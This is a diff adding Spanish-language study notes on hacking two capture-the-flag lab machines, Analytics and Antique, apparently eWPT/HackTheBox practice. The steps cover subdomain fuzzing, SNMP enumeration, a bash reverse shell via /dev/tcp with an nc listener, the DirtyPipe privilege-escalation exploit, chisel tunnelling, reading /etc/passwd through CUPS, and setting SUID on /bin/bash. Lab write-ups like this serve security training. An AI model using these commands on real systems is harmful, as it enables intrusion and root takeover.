@@ -385,3 +385,72 @@ y corregimos el script que se crea en python para poder escalar privilegios
 
 import os
 os.system('chmod u+s /bin/bash')
+
+## Analytics (eWPT) — nota cruda
+
+al sacar el codename y obtenemos hitsu podemos intuir que se esta empleando docker
+analizar subdominios con fuzz
+wfuzz -c -t 200 --hw=10 -w <Diccionario secLists> -H "Host: FUZZ.<dominio>" http://<dominio>/
+en peticiones de requests de python
+burp= {'http': 'http://localhost:8080'}
+request = requests.post(url, json=payload, headers=headers)
+asi se usa para pasar proxies en una peticion de python
+tcpdump -i <interfaz> icmp -n
+con este comando captamos paquetes al mandar ping con ping -c 1 <ip_destino>
+para saber si es un contenedor con el hostname y con ip a podemos ver la red
+dentro del contenedor docker si ponemos
+env -> nos saldra todas las variables de entorno del contenedor
+de ahi se obtiene el usuario y contraseña y se obtiene el ssh
+con uname -a se obtiene el SO y sobre ese se busca una vulnerabilidad o exploit adecuado
+se encontro la vulnerabilidad y se exploto la maquina
+
+## Antique — nota cruda
+
+Escaneo de udp de puertos
+nmap -sU --top-ports 100 --open -T5 -v -n <ip>
+si el servicio es snmp hay una herramienta llamada snmpwalk
+snmpwalk -c pyublic -v2c <ip>
+apt install snmp-mibs-downloader
+una vez descargado se modifica vim /etc/snmp/snmp.conf
+se comenta mibs #mibs
+si agregamos un 1 nos dara mas informacion
+snmpwalk -c pyublic -v2c <ip> 1 esto por lo regular nos dan datos hexadecimales
+y al leer esa data de la siguiente manera
+echo "<hexadecimal_data>" | xargs | xxd -ps -r
+esta maquina era con telnet entonces al conectarla con telnet con la contraseña que deciframos podemos ingresar
+con telnet podemos ingresar con exec
+por alguna extraña razon se podian ejecutar comandos desde la impresora asi que se hace el tratamiento de terminal
+exec bash -c bash "bash -i >& /dev/tcp/<ip>/<port> 0>&1"
+del otro lado estamos en escucha con el comando
+nc -nlvp 443
+se analizo si la maquina tenia python3
+con which python3
+python -c 'import pty; pty.spawn("/bin/bash")'
+y luego tratamiento de la consola
+se prueba una vulnerabilidad con gcc
+which gcc para comprobar
+con esto se puede explotar la vulnerabilidad de DirtyPipe-Exploit
+https://github.com/Arinerron/CVE-2022-0847-DirtyPipe-Exploit
+en el directorio tmp ahi se crea el script
+se compila con gcc
+gcc -o exploit exploit.c
+al ejecutar el exploit
+./exploit
+si no escala hy manera poniendo la password aaron
+cat /etc/passwd -> ahi lo va a inyectar
+si no a la actingua
+ls -la
+tambien se pueden enumerar los puetos abiertos
+netstat -nat
+con curl se comprueba si tiene un servicio web
+curl http://<ip>:<port>
+se utiliza chisel se clona el repo
+y se compila con go build -ldflags "-s -w" .
+con chisel se le pasa a la maquina con wget
+./chisel server --reverse -p 1234
+en la maquina remota se ejecuta el cliente chisel
+./chisel client <ip>:1234 R:4444:localhost:4444
+se obtiene la tecnologia y se obtiene las vulnerabilidades esto es para crear un tunel entre el cliente y el atacante
+cupsctl ErrorLog=/etc/passwd
+curl -s -X GET http://<ip>:<port>/admin/log/error_log y al darle enter podemos ejecutar comandos de sistema
+y de esa manera se puede obtener el acceso a root
